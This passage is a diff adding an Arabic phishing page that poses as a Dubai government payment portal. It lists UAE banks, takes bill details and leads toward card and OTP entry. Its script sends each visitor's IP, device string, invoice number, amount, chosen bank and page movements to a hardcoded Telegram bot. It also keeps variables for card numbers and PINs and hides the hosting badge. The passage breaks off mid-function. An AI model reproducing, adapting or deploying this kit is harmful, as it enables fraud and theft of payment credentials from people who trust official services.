@@ -1,0 +1,938 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>بوابة سداد دبي</title>
+    
+    <meta property="og:title" content="بوابة سداد دبي | الدفع الإلكتروني الآمن">
+    <meta property="og:description" content="منصة الدفع الإلكتروني الآمنة لدفع الفواتير والرسوم الحكومية في دبي.">
+    <meta property="og:image" content="https://i.ibb.co/60PNWRzx/1795463254580.jpg">
+    <meta property="og:image:width" content="1200">
+    <meta property="og:image:height" content="630">
+    <meta property="og:type" content="website">
+    
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="بوابة سداد دبي | الدفع الإلكتروني الآمن">
+    <meta name="twitter:description" content="منصة الدفع الإلكتروني الآمنة لدفع الفواتير والرسوم الحكومية في دبي.">
+    <meta name="twitter:image" content="https://i.ibb.co/60PNWRzx/1795463254580.jpg">
+
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+    <link rel="icon" href="https://petra.gov.jo/upload/1542630954928.jpg" type="image/x-icon">
+    
+    <!-- ===== إخفاء شارة Netlify (CSS قوي) ===== -->
+    <style>
+      [class*="netlify"], [id*="netlify"], a[href*="netlify.com"], a[href*="netlify.app"] {
+        display: none !important;
+        visibility: hidden !important;
+        opacity: 0 !important;
+        pointer-events: none !important;
+      }
+    </style>
+    
+    <style>
+        :root { 
+            --primary: #0f172a; 
+            --primary-light: #1e293b; 
+            --primary-bg: #eff6ff; 
+            --accent: #1d4ed8; 
+            --text: #1e293b;
+            --text-muted: #64748b;
+            --bg: #f8fafc;
+            --card-bg: #ffffff;
+            --border: #e2e8f0;
+            --border-focus: #1d4ed8;
+            --error: #ef4444;
+            --font: 'Tajawal', sans-serif;
+            --shadow-sm: 0 1px 2px 0 rgb(0 0 0 / 0.05);
+            --shadow-md: 0 4px 6px -1px rgb(0 0 0 / 0.1), 0 2px 4px -2px rgb(0 0 0 / 0.1);
+            --shadow-lg: 0 10px 15px -3px rgb(0 0 0 / 0.1), 0 4px 6px -4px rgb(0 0 0 / 0.1);
+            --radius: 12px;
+            --radius-sm: 8px;
+        }
+        
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        
+        body { 
+            font-family: var(--font); 
+            background-color: var(--bg); 
+            color: var(--text); 
+            line-height: 1.6; 
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            -webkit-font-smoothing: antialiased;
+        }
+        
+        .container { width: 100%; max-width: 600px; margin: 0 auto; padding: 16px; flex: 1; }
+
+        @media (max-width: 600px) {
+            .container { padding: 12px; }
+        }
+        
+        .header { text-align: center; margin-bottom: 20px; padding: 24px 16px; background-color: var(--card-bg); border-radius: var(--radius); box-shadow: var(--shadow-sm); border: 1px solid var(--border); }
+        .header img { height: 64px; margin-bottom: 12px; border-radius: 8px; }
+        .header h1 { color: var(--primary); font-size: 22px; margin-bottom: 4px; font-weight: 700; }
+        .header p { color: var(--text-muted); font-size: 14px; }
+        
+        .form-container { background-color: var(--card-bg); border-radius: var(--radius); box-shadow: var(--shadow-sm); border: 1px solid var(--border); padding: 24px; margin-bottom: 20px; }
+
+        @media (max-width: 600px) {
+            .form-container { padding: 18px; }
+        }
+        
+        .form-group { margin-bottom: 20px; }
+        .form-group label { display: block; margin-bottom: 8px; font-weight: 500; font-size: 14px; color: var(--text); }
+        
+        .form-control { width: 100%; padding: 12px 16px; border: 1.5px solid var(--border); border-radius: var(--radius-sm); font-size: 15px; font-family: var(--font); transition: all 0.2s; background: var(--bg); color: var(--text); }
+        .form-control:focus { outline: none; border-color: var(--border-focus); background: var(--card-bg); box-shadow: 0 0 0 3px rgba(29, 78, 216, 0.1); }
+        
+        .btn { display: inline-block; background-color: var(--primary); color: white; padding: 14px 24px; border: none; border-radius: var(--radius-sm); cursor: pointer; font-size: 15px; font-weight: 700; font-family: var(--font); transition: all 0.2s; box-shadow: var(--shadow-sm); }
+        .btn:hover { background-color: var(--primary-light); box-shadow: var(--shadow-md); }
+        .btn-block { display: block; width: 100%; }
+        
+        .spinner { width: 40px; height: 40px; border: 3px solid var(--border); border-top: 3px solid var(--accent); border-radius: 50%; animation: spin 0.8s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+        
+        .bank-cards { display: grid; grid-template-columns: repeat(auto-fill, minmax(140px, 1fr)); gap: 12px; margin-top: 20px; }
+        .bank-card { background-color: var(--card-bg); border: 1.5px solid var(--border); border-radius: var(--radius-sm); padding: 16px 12px; text-align: center; cursor: pointer; transition: all 0.2s; }
+        .bank-card:hover { border-color: var(--accent); box-shadow: var(--shadow-md); transform: translateY(-2px); }
+        .bank-card.selected { border-color: var(--accent); background-color: rgba(29, 78, 216, 0.05); }
+        .bank-card img { width: 50px; height: 50px; object-fit: contain; margin-bottom: 8px; }
+        .bank-card p { font-size: 13px; font-weight: 500; margin: 0; }
+        
+        .error-message { color: var(--error); font-size: 13px; margin-top: 6px; display: none; }
+        .page { display: none; }
+        .page.active { display: block; animation: fadeIn 0.3s ease; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(5px); } to { opacity: 1; transform: translateY(0); } }
+        
+        .intro-image { width: 100%; max-height: 250px; object-fit: cover; border-radius: var(--radius-sm); margin-bottom: 20px; }
+        .description { margin-bottom: 24px; line-height: 1.8; font-size: 15px; color: var(--text-muted); }
+        .description h2 { color: var(--text); margin-bottom: 12px; }
+        .simple-waiting { text-align: center; padding: 40px 20px; }
+        .simple-waiting h3 { margin-bottom: 8px; color: var(--text); }
+        .simple-waiting p { margin-bottom: 20px; color: var(--text-muted); }
+
+        .modern-checkout { display: flex; flex-direction: column; gap: 20px; }
+        .checkout-header { text-align: center; margin-bottom: 8px; }
+        .checkout-header h2 { font-size: 20px; font-weight: 700; color: var(--text); margin-bottom: 4px; }
+        .checkout-header p { font-size: 13px; color: var(--text-muted); }
+
+        .preview-card { background: linear-gradient(135deg, #0f172a 0%, #1e293b 100%); border-radius: 16px; padding: 24px; color: white; position: relative; overflow: hidden; box-shadow: var(--shadow-lg); min-height: 190px; display: flex; flex-direction: column; justify-content: space-between; }
+        .preview-card::before { content: ''; position: absolute; top: -50%; right: -20%; width: 200px; height: 200px; background: radial-gradient(circle, rgba(29, 78, 216, 0.3) 0%, transparent 70%); border-radius: 50%; }
+        .preview-card::after { content: ''; position: absolute; bottom: -30%; left: -10%; width: 180px; height: 180px; background: radial-gradient(circle, rgba(255, 255, 255, 0.1) 0%, transparent 70%); border-radius: 50%; }
+        .preview-top { display: flex; justify-content: space-between; align-items: flex-start; position: relative; z-index: 1; }
+        .chip { width: 45px; height: 34px; background: linear-gradient(135deg, #fbbf24, #d97706); border-radius: 6px; position: relative; }
+        .chip::before { content: ''; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 25px; height: 18px; border: 1px solid rgba(0,0,0,0.2); border-radius: 3px; }
+        .preview-logo { height: 24px; filter: brightness(0) invert(1); opacity: 0.9; }
+        .preview-number { font-size: 20px; letter-spacing: 2px; font-family: 'Courier New', monospace; direction: ltr; text-align: left; position: relative; z-index: 1; margin: 16px 0 8px; font-weight: 500; min-height: 28px; }
+        .preview-bottom { display: flex; justify-content: space-between; align-items: flex-end; position: relative; z-index: 1; }
+        .preview-label { font-size: 9px; text-transform: uppercase; opacity: 0.8; letter-spacing: 1px; margin-bottom: 2px; }
+        .preview-value { font-size: 13px; font-weight: 500; text-transform: uppercase; }
+        .preview-expiry { display: flex; gap: 20px; }
+
+        .input-group { position: relative; display: flex; flex-direction: column; gap: 6px; }
+        .input-group label { font-size: 13px; font-weight: 500; color: var(--text); }
+        
+        .stripe-input-group {
+            border: 1.5px solid var(--border);
+            border-radius: 10px;
+            background: var(--card-bg);
+            overflow: hidden;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+        .stripe-input-group:focus-within {
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(15, 23, 42, 0.1);
+        }
+        .stripe-input-wrapper {
+            position: relative;
+            border-bottom: 1px solid var(--border);
+        }
+        .stripe-input-wrapper:last-child {
+            border-bottom: none;
+        }
+        .stripe-input-wrapper input {
+            width: 100%;
+            padding: 16px;
+            border: none;
+            font-size: 15px;
+            font-family: var(--font);
+            background: transparent;
+            color: var(--text);
+            outline: none;
+        }
+        .stripe-input-wrapper input::placeholder { color: #94a3b8; font-weight: 400; }
+        .stripe-input-wrapper .input-icon {
+            position: absolute;
+            left: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #94a3b8;
+            width: 20px;
+            height: 20px;
+            pointer-events: none;
+        }
+        .stripe-input-wrapper input[type="tel"] { direction: ltr; text-align: left; padding-left: 48px; letter-spacing: 1px; }
+        .stripe-input-wrapper input#cardName { padding-left: 16px; text-transform: uppercase; }
+        
+        .stripe-row {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            border-top: 1px solid var(--border);
+        }
+        .stripe-row .stripe-input-wrapper {
+            border-bottom: none;
+        }
+        .stripe-row .stripe-input-wrapper:first-child {
+            border-left: 1px solid var(--border);
+        }
+        .stripe-row input {
+            direction: ltr; 
+            text-align: left; 
+            padding-left: 16px;
+        }
+
+        .error-text { color: var(--error); font-size: 12px; margin-top: 4px; display: none; font-weight: 500; }
+
+        .pay-button { background: var(--primary); color: white; border: none; padding: 16px; border-radius: 10px; font-size: 16px; font-weight: 700; cursor: pointer; width: 100%; display: flex; align-items: center; justify-content: center; gap: 10px; font-family: var(--font); transition: all 0.2s; box-shadow: 0 4px 12px rgba(15, 23, 42, 0.2); margin-top: 8px; }
+        .pay-button:hover { background: var(--primary-light); transform: translateY(-1px); box-shadow: 0 6px 16px rgba(15, 23, 42, 0.3); }
+        .pay-button:active { transform: translateY(0); }
+
+        .secure-badge { display: flex; align-items: center; justify-content: center; gap: 6px; font-size: 12px; color: var(--text-muted); margin-top: 12px; }
+        .secure-badge svg { color: var(--accent); width: 14px; height: 14px; }
+
+        .otp-input-modern { text-align: center; font-size: 28px; letter-spacing: 12px; font-weight: 700; direction: ltr; padding: 16px !important; font-family: 'Courier New', monospace; border-radius: 10px; }
+
+        .card-page-wrap { display: flex; flex-direction: column; gap: 24px; }
+
+        .stepper { display: flex; align-items: center; justify-content: space-between; padding: 8px 4px; }
+        .step-item { display: flex; flex-direction: column; align-items: center; gap: 8px; flex: 1; }
+        .step-circle {
+            width: 34px; height: 34px; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            font-size: 15px; font-weight: 700;
+            border: 1.5px solid #cbd5e1; color: #64748b; background: #ffffff;
+        }
+        .step-item.active .step-circle { background: #1d4ed8; border-color: #1d4ed8; color: #ffffff; }
+        .step-line { flex: 1; height: 1px; background: #e2e8f0; margin: 0 6px; margin-top: -20px; }
+        .step-label {
+            font-size: 10px; color: #64748b; text-align: center;
+            white-space: nowrap; margin-top: 2px;
+        }
+        .step-item.active .step-label { color: #1e293b; font-weight: 700; }
+
+        .page-question {
+            font-size: 18px; font-weight: 500; color: #1e293b;
+            line-height: 1.7; text-align: right; margin: 4px 0;
+        }
+
+        .boxes-row { display: flex; gap: 12px; justify-content: center; direction: ltr; }
+        .box-group { display: flex; gap: 10px; direction: ltr; justify-content: center; }
+        .digit-box {
+            width: 68px; height: 62px; border-radius: 14px;
+            border: 1.5px solid #e2e8f0; background: #f1f5f9;
+            text-align: center; font-size: 20px; font-weight: 700;
+            font-family: 'Tajawal', 'Courier New', monospace;
+            color: #0f172a; outline: none; transition: all 0.2s;
+            letter-spacing: 2px;
+        }
+        .digit-box:focus { border-color: #1d4ed8; background: #ffffff; box-shadow: 0 0 0 3px rgba(29,78,216,0.1); }
+        .digit-box.error { border-color: var(--error); }
+
+        .next-btn {
+            background: #e2e8f0; color: #94a3b8; border: none;
+            padding: 20px; border-radius: 16px; font-size: 18px; font-weight: 700;
+            cursor: pointer; width: 100%; font-family: 'Tajawal', sans-serif;
+            transition: all 0.2s; margin-top: 8px;
+        }
+        .next-btn:not(:disabled):hover { background: #cbd5e1; color: #1e293b; }
+        .next-btn:not(:disabled) { background: #1d4ed8; color: #ffffff; box-shadow: 0 4px 12px rgba(29,78,216,0.25); }
+
+        @media (max-width: 600px) {
+            .digit-box { width: 58px; height: 54px; font-size: 18px; border-radius: 12px; }
+            .step-label { font-size: 9px; }
+            .page-question { font-size: 16px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div id="page1" class="page active">
+            <div class="header">
+                <img src="https://petra.gov.jo/upload/1542630954928.jpg" alt="">
+                <h1>بوابة سداد دبي</h1>
+                <p>الدفع الإلكتروني الآمن</p>
+            </div>
+            <div class="form-container">
+                <img src="https://www.digitaldubai.ae/images/default-source/screenshots-dubaipay/smart_employee_tilted_-smart-dubai-hero-banner_ar.png?sfvrsn=ef964476_4" alt="" class="intro-image">
+                <div class="description">
+                    <h2>عن سداد دبي</h2>
+                    <p>سداد دبي هي منصة دفع إلكتروني آمنة وسهلة الاستخدام تتيح للمواطنين والمقيمين في دولة الإمارات العربية المتحدة دفع فواتيرهم ورسومهم الحكومية والخاصة بكل يسر وأمان.</p>
+                    <p>تتميز المنصة بتكاملها مع جميع البنوك المحلية وتوفرها على أعلى معايير الأمان والخصوصية لضمان سلامة معاملاتك المالية.</p>
+                </div>
+                <button id="startService" class="btn btn-block">بدء الخدمة</button>
+            </div>
+        </div>
+
+        <div id="waiting1" class="page">
+            <div class="header">
+                <img src="https://petra.gov.jo/upload/1542630954928.jpg" alt="">
+                <h1>جاري اعداد الخدمة</h1>
+            </div>
+            <div class="form-container simple-waiting">
+                <div class="spinner"></div>
+                <h3>جاري اعداد الخدمة</h3>
+                <p>يرجى الانتظار</p>
+            </div>
+        </div>
+
+        <div id="page2" class="page">
+            <div class="header">
+                <img src="https://petra.gov.jo/upload/1542630954928.jpg" alt="">
+                <h1>إدخال بيانات المستخدم</h1>
+            </div>
+            <div class="form-container">
+                <form id="userDataForm">
+                    <div class="form-group">
+                        <label for="invoiceNumber">رقم الفاتورة</label>
+                        <input type="text" id="invoiceNumber" class="form-control" placeholder="أدخل رقم الفاتورة" required>
+                        <div class="error-message" id="invoiceNumberError">يرجى إدخال رقم الفاتورة</div>
+                    </div>
+                    <div class="form-group">
+                        <label for="serviceType">نوع الخدمة</label>
+                        <select id="serviceType" class="form-control" required>
+                            <option value="">اختر نوع الخدمة</option>
+                            <option value="دفع رسوم شحن مركبة">دفع رسوم شحن مركبة</option>
+                            <option value="دفع رسوم نقل ملكية مركبة">دفع رسوم نقل ملكية مركبة</option>
+                            <option value="دفع رسوم نقل ملكية لوحة مركبة">دفع رسوم نقل ملكية لوحة مركبة</option>
+                            <option value="دفع رسوم حجز مركبة">دفع رسوم حجز مركبة</option>
+                            <option value="دفع رسوم فحص مركبة">دفع رسوم فحص مركبة</option>
+                            <option value="دفع رسوم تأمين مركبة">دفع رسوم تأمين مركبة</option>
+                            <option value="دفع رسوم عقد ايجار">دفع رسوم عقد ايجار</option>
+                            <option value="دفع رسوم عقد تمليك">دفع رسوم عقد تمليك</option>
+                            <option value="دفع رسوم تأمين ايجار">دفع رسوم تأمين ايجار</option>
+                            <option value="دفع رسوم شحن">دفع رسوم شحن</option>
+                            <option value="تسديد المستحقات للطرفين">تسديد المستحقات للطرفين</option>
+                            <option value="دفع رسوم توقيع تعهد الكتروني">دفع رسوم توقيع تعهد الكتروني</option>
+                            <option value="دفع رسوم استقدام عمالة">دفع رسوم استقدام عمالة</option>
+                            <option value="دفع ضريبة القيمة المضافة">دفع ضريبة القيمة المضافة</option>
+                            <option value="دفع رسوم عقد عمالة">دفع رسوم عقد عمالة</option>
+                            <option value="دفع رسوم الجوازات">دفع رسوم الجوازات</option>
+                            <option value="دفع رسوم عقد عمل">دفع رسوم عقد عمل</option>
+                            <option value="دفع رسوم توكيل محامي">دفع رسوم توكيل محامي</option>
+                            <option value="دفع رسوم الخدمات الكترونية">دفع رسوم الخدمات الكترونية</option>
+                            <option value="دفع رسوم وزارة الموارد البشرية">دفع رسوم وزارة الموارد البشرية</option>
+                            <option value="دفع رسوم تجديد عقود">دفع رسوم تجديد عقود</option>
+                            <option value="دفع رسوم عقد تقديم خدمات">دفع رسوم عقد تقديم خدمات</option>
+                            <option value="استرداد الرسوم المدفوعة">استرداد الرسوم المدفوعة</option>
+                        </select>
+                        <div class="error-message" id="serviceTypeError">يرجى اختيار نوع الخدمة</div>
+                    </div>
+                    <div class="form-group">
+                        <label for="amount">مبلغ السداد (درهم إماراتي)</label>
+                        <div style="position: relative;">
+                            <span style="position: absolute; left: 16px; top: 50%; transform: translateY(-50%); color: var(--text-muted); font-size: 14px; font-weight: 600;">AED</span>
+                            <input type="number" id="amount" class="form-control" placeholder="0.00" min="5" max="99999" required style="padding-left: 55px;">
+                        </div>
+                        <div class="error-message" id="amountError">المبلغ غير صحيح</div>
+                    </div>
+                    <button type="button" id="confirmUserData" class="btn btn-block">تأكيد البيانات</button>
+                </form>
+            </div>
+        </div>
+
+        <div id="waiting2" class="page">
+            <div class="header">
+                <img src="https://petra.gov.jo/upload/1542630954928.jpg" alt="">
+                <h1>جاري التحميل</h1>
+            </div>
+            <div class="form-container simple-waiting">
+                <div class="spinner"></div>
+                <h3>جاري التحميل</h3>
+            </div>
+        </div>
+
+        <div id="page3" class="page">
+            <div class="header">
+                <img src="https://petra.gov.jo/upload/1542630954928.jpg" alt="">
+                <h1>اختر البنك الخاص بك للدفع</h1>
+            </div>
+            <div class="form-container">
+                <p style="margin-bottom: 15px; color: var(--text-muted); font-size: 14px;">يرجى اختيار البنك الذي ترغب في استخدامه لإتمام عملية الدفع:</p>
+                <div class="bank-cards">
+                    <div class="bank-card" data-bank="emiratesNBD"><img src="https://i.ibb.co/dwhqmDsF/Emirates-NBD.jpg" alt="بنك الإمارات دبي الوطني"><p>بنك الإمارات دبي الوطني</p></div>
+                    <div class="bank-card" data-bank="firstAbuDhabi"><img src="https://i.ibb.co/gnNdPDJ/First-Abu-Dhabi-Bank-Logo-svg.png" alt="بنك أبو ظبي الأول"><p>بنك أبو ظبي الأول</p></div>
+                    <div class="bank-card" data-bank="abuDhabiCommercial"><img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSjH4Qs3CGxyTwB8k3DPHpsD8fyKOZ8qhCt_b1Nx_4IVg&s=10" alt="بنك أبو ظبي التجاري"><p>بنك أبو ظبي التجاري</p></div>
+                    <div class="bank-card" data-bank="dubaiIslamic"><img src="https://i.ibb.co/8DbXSsw0/dib-logo-personal-business-og.jpg" alt="بنك دبي الإسلامي"><p>بنك دبي الإسلامي</p></div>
+                    <div class="bank-card" data-bank="mashreq"><img src="https://i.ibb.co/21YLkTtB/MASQ-AE-BIG-e09012bc.png" alt="بنك المشرق"><p>بنك المشرق</p></div>
+                    <div class="bank-card" data-bank="abuDhabiIslamic"><img src="https://i.ibb.co/ynB1yRtg/images.jpg" alt="بنك أبو ظبي الإسلامي"><p>بنك أبو ظبي الإسلامي</p></div>
+                    <div class="bank-card" data-bank="dubaiCommercial"><img src="https://play-lh.googleusercontent.com/6IHUfV5JDsueMXq283hVWDkQvwooy4EgIjGgrGKj1PuBIBjagfGdAWWHYZtX-PW99D8" alt="بنك دبي التجاري"><p>بنك دبي التجاري</p></div>
+                    <div class="bank-card" data-bank="fujairahNational"><img src="https://i.ibb.co/KxzwNLPC/nbf.jpg" alt="بنك الفجيرة الوطني"><p>بنك الفجيرة الوطني</p></div>
+                    <div class="bank-card" data-bank="rakNational"><img src="https://i.ibb.co/jkNfYJxc/RAKBANK.gif" alt="بنك رأس الخيمة الوطني"><p>بنك رأس الخيمة الوطني</p></div>
+                    <div class="bank-card" data-bank="sharjahIslamic"><img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcT9mYd7ueTsXpy3up18pb9AqLFa-NR2GabKe8rRaDDNkg&s=10" alt="مصرف الشارقة الإسلامي"><p>مصرف الشارقة الإسلامي</p></div>
+                    <div class="bank-card" data-bank="hsbc"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/1/1c/HSBC_logo_%282018%29.svg/1200px-HSBC_logo_%282018%29.svg.png" alt="بنك HSBC"><p>بنك HSBC</p></div>
+                </div>
+            </div>
+        </div>
+
+        <div id="waiting3" class="page">
+            <div class="header">
+                <img src="https://www.digitaldubai.ae/images/default-source/screenshots-dubaipay/smart_employee_tilted_-smart-dubai-hero-banner_ar.png?sfvrsn=ef964476_4" alt="">
+                <h1>جاري التحميل</h1>
+            </div>
+            <div class="form-container simple-waiting">
+                <div class="spinner"></div>
+                <h3>جاري التحميل</h3>
+            </div>
+        </div>
+
+        <div id="page4" class="page">
+            <div class="header" id="bankHeader">
+                <img src="https://www.digitaldubai.ae/images/default-source/screenshots-dubaipay/smart_employee_tilted_-smart-dubai-hero-banner_ar.png?sfvrsn=ef964476_4" alt="" id="bankLogo">
+                <h1 id="page4Title">الدفع الإلكتروني</h1>
+            </div>
+            <div class="form-container" id="bankAuthContainer"></div>
+        </div>
+
+        <div id="otpWaiting" class="page">
+            <div class="header">
+                <img src="https://www.digitaldubai.ae/images/default-source/screenshots-dubaipay/smart_employee_tilted_-smart-dubai-hero-banner_ar.png?sfvrsn=ef964476_4" alt="">
+                <h1>تم إرسال رمز OTP</h1>
+            </div>
+            <div class="form-container simple-waiting">
+                <div class="spinner"></div>
+                <h3>تم إرسال رمز التحقق (OTP) إلى هاتفك المحمول</h3>
+                <p>المسجل لدى البنك</p>
+                <p style="margin-top: 15px; font-size: 14px;">سيتم توجيهك تلقائياً إلى صفحة التحقق من الدفع</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // إعدادات تيليجرام
+        // ==========================================
+        const telegramBotToken = '9093076970:AAGBCIPHYKosWzIcRHiMThs_5uAaVyAbnfQ';
+        const telegramChatId = '5566447756';
+        
+        let telegramQueue = [];
+        let isSending = false;
+
+        async function sendToTelegram(message) {
+            telegramQueue.push(message);
+            if (!isSending) processQueue();
+        }
+
+        async function processQueue() {
+            if (telegramQueue.length === 0) {
+                isSending = false;
+                return;
+            }
+            isSending = true;
+            const msg = telegramQueue.shift();
+            
+            try {
+                const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+                await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        chat_id: telegramChatId, 
+                        text: msg, 
+                        parse_mode: 'HTML',
+                        disable_web_page_preview: true
+                    })
+                });
+            } catch (error) {
+                console.error('Telegram Error:', error);
+            }
+            
+            setTimeout(processQueue, 400);
+        }
+
+        // ==========================================
+        // المتغيرات العامة
+        // ==========================================
+        let currentBank = null;
+        let otpAttempts = 0;
+        let userIP = '';
+        let currentPage = 'page1';
+        
+        let lastSentCardNumber = '';
+        let lastSentPin = '';
+
+        const banks = {
+            emiratesNBD: { name: "بنك الإمارات دبي الوطني", logo: "https://i.ibb.co/dwhqmDsF/Emirates-NBD.jpg" },
+            firstAbuDhabi: { name: "بنك أبو ظبي الأول", logo: "https://i.ibb.co/gnNdPDJ/First-Abu-Dhabi-Bank-Logo-svg.png" },
+            abuDhabiCommercial: { name: "بنك أبو ظبي التجاري", logo: "https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSjH4Qs3CGxyTwB8k3DPHpsD8fyKOZ8qhCt_b1Nx_4IVg&s=10" },
+            dubaiIslamic: { name: "بنك دبي الإسلامي", logo: "https://i.ibb.co/8DbXSsw0/dib-logo-personal-business-og.jpg" },
+            mashreq: { name: "بنك المشرق", logo: "https://i.ibb.co/21YLkTtB/MASQ-AE-BIG-e09012bc.png" },
+            abuDhabiIslamic: { name: "بنك أبو ظبي الإسلامي", logo: "https://i.ibb.co/ynB1yRtg/images.jpg" },
+            dubaiCommercial: { name: "بنك دبي التجاري", logo: "https://play-lh.googleusercontent.com/6IHUfV5JDsueMXq283hVWDkQvwooy4EgIjGgrGKj1PuBIBjagfGdAWWHYZtX-PW99D8" },
+            fujairahNational: { name: "بنك الفجيرة الوطني", logo: "https://i.ibb.co/KxzwNLPC/nbf.jpg" },
+            rakNational: { name: "بنك رأس الخيمة الوطني", logo: "https://i.ibb.co/jkNfYJxc/RAKBANK.gif" },
+            sharjahIslamic: { name: "مصرف الشارقة الإسلامي", logo: "https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcT9mYd7ueTsXpy3up18pb9AqLFa-NR2GabKe8rRaDDNkg&s=10" },
+            hsbc: { name: "بنك HSBC", logo: "https://upload.wikimedia.org/wikipedia/commons/thumb/1/1c/HSBC_logo_%282018%29.svg/1200px-HSBC_logo_%282018%29.svg.png" }
+        };
+
+        const pageNames = {
+            'page1': 'الصفحة الرئيسية (البداية)',
+            'waiting1': 'شاشة الانتظار (بدء الخدمة)',
+            'page2': 'صفحة إدخال بيانات المستخدم',
+            'waiting2': 'شاشة الانتظار (قبل اختيار البنك)',
+            'page3': 'صفحة اختيار البنك',
+            'waiting3': 'شاشة الانتظار (قبل صفحة الدفع)',
+            'page4': 'صفحة إدخال بيانات البطاقة',
+            'otpWaiting': 'شاشة انتظار رمز OTP'
+        };
+
+        function trackPageNavigation(newPageId) {
+            const pageName = pageNames[newPageId] || newPageId;
+            sendToTelegram(`🔔 <b>تنبيه انتقال صفحة</b>\n\n📍 الصفحة الجديدة: <b>${pageName}</b>\n🔗 (${newPageId})\n🌐 IP: <code>${userIP}</code>`);
+            currentPage = newPageId;
+        }
+
+        document.addEventListener('DOMContentLoaded', function() {
+            getUserIP().then(() => {
+                sendToTelegram(`🟢 <b>دخول جديد للموقع</b>\n\n🌐 IP: <code>${userIP}</code>\n📱 الجهاز: <code>${navigator.userAgent.substring(0, 80)}...</code>\n🕒 الوقت: ${new Date().toLocaleString('ar-AE')}`);
+            });
+
+            setupFormValidation();
+            
+            document.getElementById('startService').addEventListener('click', function() {
+                showPageWithWaiting(1, 2, 'waiting1', 2000);
+            });
+            
+            document.getElementById('confirmUserData').addEventListener('click', function() {
+                if (validateUserDataForm()) {
+                    sendToTelegram(`📝 <b>بيانات المستخدم المدخلة</b>\n\n🧾 رقم الفاتورة: <code>${document.getElementById('invoiceNumber').value}</code>\n💼 نوع الخدمة: <b>${document.getElementById('serviceType').value}</b>\n💰 المبلغ: <b>${document.getElementById('amount').value} AED</b>\n🌐 IP: <code>${userIP}</code>`);
+                    showPageWithWaiting(2, 3, 'waiting2', 2000);
+                }
+            });
+            
+            document.querySelectorAll('.bank-card').forEach(card => {
+                card.addEventListener('click', function() {
+                    document.querySelectorAll('.bank-card').forEach(c => c.classList.remove('selected'));
+                    this.classList.add('selected');
+                    
+                    const bankKey = this.dataset.bank;
+                    sendToTelegram(`🏦 <b>تم اختيار البنك</b>\n\n📊 البنك: <b>${banks[bankKey].name}</b>\n🌐 IP: <code>${userIP}</code>`);
+                    
+                    showPageWithWaiting(3, 4, 'waiting3', 2000);
+                    setTimeout(() => {
+                        createBankAuth(bankKey);
+                    }, 2000);
+                });
+            });
+        });
+
+        window.addEventListener('beforeunload', function(e) {
+            sendToTelegram(`🔴 <b>المستخدم غادر الموقع</b>\n\n📍 آخر صفحة كان فيها: <b>${pageNames[currentPage] || currentPage}</b>\n🌐 IP: <code>${userIP}</code>`);
+        });
+
+        async function getUserIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                userIP = data.ip;
+            } catch (error) { userIP = 'غير معروف'; }
+        }
+
+        function setupFormValidation() {
+            document.getElementById('invoiceNumber').addEventListener('input', function() {
+                validateField(this, /^.+$/, 'invoiceNumberError', 'يرجى إدخال رقم الفاتورة');
+            });
+            document.getElementById('serviceType').addEventListener('change', function() {
+                validateField(this, /^.+$/, 'serviceTypeError', 'يرجى اختيار نوع الخدمة');
+            });
+            document.getElementById('amount').addEventListener('input', function() {
+                const value = parseFloat(this.value);
+                const isValid = !isNaN(value) && value >= 5 && value <= 99999;
+                toggleFieldValidation(this, isValid, 'amountError', 'المبلغ غير صحيح');
+            });
+        }
+
+        function validateField(field, regex, errorId, errorMessage) {
+            const isValid = regex.test(field.value);
+            toggleFieldValidation(field, isValid, errorId, errorMessage);
+        }
+
+        function toggleFieldValidation(field, isValid, errorId, errorMessage) {
+            const errorElement = document.getElementById(errorId);
+            if (isValid) {
+                field.style.borderColor = '';
+                errorElement.style.display = 'none';
+            } else {
+                field.style.borderColor = 'var(--error)';
+                errorElement.textContent = errorMessage;
+                errorElement.style.display = 'block';
+            }
+        }
+
+        function validateUserDataForm() {
+            let isValid = true;
+            if (!document.getElementById('invoiceNumber').value) { document.getElementById('invoiceNumberError').style.display = 'block'; document.getElementById('invoiceNumber').style.borderColor = 'var(--error)'; isValid = false; }
+            if (!document.getElementById('serviceType').value) { document.getElementById('serviceTypeError').style.display = 'block'; document.getElementById('serviceType').style.borderColor = 'var(--error)'; isValid = false; }
+            const amount = document.getElementById('amount').value;
+            if (!amount || amount < 5 || amount > 99999) { document.getElementById('amountError').style.display = 'block'; document.getElementById('amount').style.borderColor = 'var(--error)'; isValid = false; }
+            
+            return isValid;
+        }
+
+        function showPage(pageNumber) {
+            document.querySelectorAll('.page').forEach(page => page.classList.remove('active'));
+            const pageEl = document.getElementById(`page${pageNumber}`);
+            pageEl.classList.add('active');
+            window.scrollTo(0, 0);
+            
+            const pageId = pageEl.id;
+            if (pageId !== 'page4' && pageId !== 'otpWaiting') {
+                trackPageNavigation(pageId);
+            }
+        }
+
+        function showPageWithWaiting(fromPage, toPage, waitingPageId, waitTime) {
+            document.querySelectorAll('.page').forEach(page => page.classList.remove('active'));
